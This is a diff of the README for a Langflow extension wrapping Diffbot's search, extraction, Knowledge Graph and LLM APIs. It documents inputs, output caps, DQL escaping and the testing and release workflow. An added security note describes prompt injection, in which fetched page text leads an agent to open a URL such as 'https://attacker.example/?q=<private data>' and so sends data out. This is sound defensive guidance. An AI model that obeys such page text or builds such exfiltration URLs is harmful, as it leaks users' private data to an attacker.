@@ -57,6 +57,9 @@ Security notes:
 - The token is never a tool argument and is never visible to the model.
 - The components do not read server environment variables or `~/.diffbot` themselves, so one operator's token is never shared with other users by accident.
 - Set `LANGFLOW_REMOVE_API_KEYS=True` on shared instances, and leave keys out when exporting flows.
+- Treat fetched page and search text as untrusted input to the agent. Text on a page could prompt an agent to extract a
+  URL such as `https://attacker.example/?q=<private data>`, which carries that data out. Do not combine Diffbot Extract
+  with tools that read private data unless Langflow's tool approval is on.
 
 ## Components
 
@@ -66,14 +69,16 @@ Inputs marked ✱ are exposed to agents in Tool Mode. Numeric options are advanc
 Inputs: ✱ Query; Max Results (1–50), Snippet Length, Max Tokens. Outputs: Results (`Data` list), Table (`DataFrame`).
 
 ### Diffbot Extract
-Inputs: ✱ URL, ✱ Page Type (`analyze` returns Markdown; others return structured fields); Fetch Timeout, Max Characters.
-Outputs: Markdown (`Message`), Data.
+Inputs: ✱ URL, ✱ Page Type (`analyze` returns Markdown; others return the structured fields as JSON, then the body);
+Fetch Timeout (1,000–120,000 ms), Max Characters (default 20,000; `0` means no cap). Outputs: Markdown (`Message`), Data.
+The cap does not apply to the `objects` field of Data. A URL without a scheme gets `https://`; URLs with credentials,
+`localhost`, or non-public IP addresses are rejected.
 
 ### Diffbot Organization Search
 Builds a DQL `type:Organization` query from ✱ Organization Name (`name`), ✱ Homepage (`homepageUri`),
 ✱ Industry (`categories.name`), ✱ City / Country (`location.city.name`, `location.country.name`), ✱ Ownership
 (`isPublic`), and advanced employee and revenue ranges (`nbEmployees`, `revenue.value`).
-At least one filter is required. Outputs: Results, Table. *Full Records* returns untrimmed entities.
+At least one filter is required. Outputs: Results, Table. *Full Records* returns complete entities.
 
 ### Diffbot Person Search
 ✱ Person Name (`name`), ✱ Employer and ✱ Job Title (`employments`; matched on the same role when both are set),
@@ -83,15 +88,23 @@ At least one filter is required. Outputs: Results, Table. *Full Records* returns
 ✱ Mentions (comma-separated, up to 5; `tags.label`), ✱ Article Text (`text`), ✱ Article Title (`title`),
 ✱ Publisher (`siteName`), ✱ Language, ✱ Since / Until (`YYYY-MM-DD`; `date`). Needs a narrowing filter
 (language alone is not enough); results are newest first.
+By default the Knowledge Graph searches only about the last 6 months. When Since or Until is more than 150 days old,
+the component asks for the full archive (`searchArchive=1`). There is no Offset.
 
 Search values are always escaped into quoted DQL string literals, so a value such as `foo" OR type:Person` cannot add clauses.
 
 ### Diffbot KG Query (DQL)
-✱ DQL Query (raw), Max Results (1–1000), Offset. For experts.
+✱ DQL Query (raw), Max Results (1–1000), Offset (not supported for `type:Article`). For experts.
+
+Raw DQL and *Full Records* output is limited: strings are cut at 4,000 characters, and whole rows stop being added after
+100,000 characters (at least one row is returned). The component status shows "showing N of M" when rows were dropped.
 
 ### Diffbot LLM Ask
 ✱ Prompt; System Prompt, JSON Schema (advanced). Outputs: Answer (`Message`), Structured (`Data`).
 The response stream is collected into one message.
+
+Connecting both outputs of a component sends one request per run. The exception is LLM Ask without a JSON Schema,
+where Answer and Structured are different requests.
 
 ## Using with Agents (Tool Mode)
 
@@ -122,12 +135,14 @@ uv sync
 uv run pytest                       # offline unit tests
 uv run ruff check . && uv run ruff format --check . && uv run pyright
 uv run lfx extension validate src/lfx_diffbot
-DIFFBOT_API_TOKEN=... uv run pytest -m live   # real API calls
+DIFFBOT_API_TOKEN=... uv run pytest -m live   # 7 real API calls (costs credits)
 ```
 
 Releases are tag-driven (`release.yml`, PyPI trusted publishing). Nothing publishes until a maintainer pushes a `v*` tag.
 The version in `pyproject.toml` and `src/lfx_diffbot/extension.json` must match the tag.
 Live and integration workflows run on pushes to `main`, manual dispatch, and on the 1st and 15th of each month.
+Live tests never run on pull requests. Without the `DIFFBOT_API_TOKEN` repository secret, push and scheduled runs
+skip them with a warning, and a manual run fails.
 
 ## License
 
